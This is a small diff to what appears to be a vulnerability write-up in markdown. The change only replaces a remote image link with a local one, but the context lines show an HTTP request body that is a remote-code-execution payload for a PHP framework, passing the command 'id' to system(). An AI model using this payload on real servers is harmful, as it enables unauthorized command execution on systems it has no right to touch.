@@ -23,4 +23,4 @@ Content-Type: application/x-www-form-urlencoded
 s=id&_method=__construct&method=POST&filter[]=system
 ```
 
-![img](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202407071932283.png)
+![img](images/ioQZo202407071932283.png)
